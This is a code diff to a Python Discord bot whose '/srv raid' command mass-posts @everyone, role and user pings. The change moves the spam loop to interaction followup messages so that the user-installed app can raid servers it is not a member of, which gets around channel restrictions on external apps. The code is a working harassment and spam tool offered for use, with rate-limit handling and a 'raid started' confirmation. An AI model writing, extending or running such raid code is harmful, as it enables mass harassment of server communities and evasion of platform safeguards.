@@ -1,5 +1,5 @@
 # language: Python, file: bot.py
-# Raid checker + /srv raid — loads @everyone + blank lines from spam.txt.
+# Raid checker + /srv raid — uses followup messages so User-Install works in servers without bot membership.
 # Run: DISCORD_TOKEN="YOUR_TOKEN" python3 bot.py
 
 import asyncio
@@ -109,17 +109,18 @@ async def raidcheck_cmd(interaction: discord.Interaction):
     await interaction.response.send_message(embed=embed, ephemeral=True)
 
 
-async def spam_task(ch: discord.TextChannel):
+async def spam_followup(interaction: discord.Interaction):
     for i in range(SPAM_COUNT):
         await gate()
         try:
-            await ch.send(
+            await interaction.followup.send(
                 SPAM_PING_TEXT,
+                ephemeral=False,
                 allowed_mentions=discord.AllowedMentions(everyone=True, users=True, roles=True),
             )
-            print(f"[raid] sent {i+1}/{SPAM_COUNT}")
+            print(f"[raid] sent followup {i+1}/{SPAM_COUNT}")
         except discord.Forbidden:
-            print("[raid] Forbidden — channel blocks external app messages")
+            print("[raid] Forbidden — cannot post followup in this channel")
             break
         except discord.HTTPException as e:
             if e.status == 429:
@@ -153,9 +154,7 @@ async def srv_cmd(interaction: discord.Interaction, action: app_commands.Choice[
         await interaction.followup.send(embed=embed, ephemeral=True)
         return
 
-    ch = interaction.channel
-    if isinstance(ch, discord.TextChannel):
-        asyncio.create_task(spam_task(ch))
+    asyncio.create_task(spam_followup(interaction))
 
     try:
         await interaction.followup.send("✅ raid started", ephemeral=True)
